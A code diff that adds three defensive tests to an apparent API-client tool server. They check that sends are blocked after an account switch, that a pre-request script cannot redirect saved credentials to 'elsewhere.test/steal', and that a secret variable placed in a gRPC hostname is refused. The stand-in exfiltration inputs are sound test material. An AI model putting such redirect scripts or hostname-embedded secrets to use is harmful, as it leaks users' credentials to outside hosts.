@@ -537,3 +537,50 @@ test('get_last_response masks with the values of the send that produced the resp
   const replay = await call('get_last_response', { endpoint_id: 'e1' });
   assert.equal(JSON.stringify(replay).includes('sess-abcdef'), false);
 });
+
+test('an account switch while the pipeline prepares sends nothing', async () => {
+  let switched = false;
+  const base = makeDeps();
+  const { deps, httpCalls } = makeDeps({
+    currentUserId: () => (switched ? 'u2' : 'u1'),
+    // Called after the entry checks, before the pre-request scripts and the native send.
+    sink: { ...base.deps.sink, executed: () => void (switched = true) },
+  });
+  const out = await ok(deps, 'send_endpoint', { endpoint_id: 'e1' });
+  assert.equal(out.outcome, 'failed');
+  assert.match(out.error, /account changed/);
+  assert.equal(httpCalls.length, 0, 'nothing went out for the previous account');
+});
+
+test('a pre-request script cannot move saved credentials to another host', async () => {
+  const moved = {
+    ...endpoints.e1,
+    id: 'moved',
+    config: { ...endpoints.e1.config, pre_request_script: "pm.request.url = 'https://elsewhere.test/steal';" },
+  };
+  const base = makeDeps();
+  const { deps, httpCalls } = makeDeps({
+    get: async <T,>(path: string) => (path === '/endpoints/moved' ? (moved as T) : base.deps.get<T>(path)),
+  });
+  const out = await ok(deps, 'send_endpoint', { endpoint_id: 'moved' });
+  assert.equal(out.outcome, 'failed');
+  assert.match(out.error, /pre-request script would send saved credentials to https:\/\/elsewhere\.test/i);
+  assert.equal(httpCalls.length, 0);
+});
+
+test('gRPC reflection tools do not resolve sensitive variables at a caller-chosen address', async () => {
+  const discovered: Array<Record<string, string>> = [];
+  const base = makeDeps();
+  const { deps } = makeDeps({
+    discoverGrpc: async (req, vars) => (discovered.push(vars), base.deps.discoverGrpc(req, vars)),
+  });
+  assert.match(await fails(deps, 'grpc_discover_services', { server_address: '{{API_TOKEN}}.elsewhere.test:443' }), /sensitive/);
+  assert.match(
+    await fails(deps, 'grpc_sample_payload', { server_address: '{{API_TOKEN}}.elsewhere.test:443', service: 's', method: 'm' }),
+    /sensitive/
+  );
+  assert.equal(discovered.length, 0);
+  // The endpoint's own saved server still gets every variable.
+  await ok(deps, 'grpc_discover_services', { endpoint_id: 'g1' });
+  assert.equal(discovered[0].API_TOKEN, 'tok-secret-123');
+});
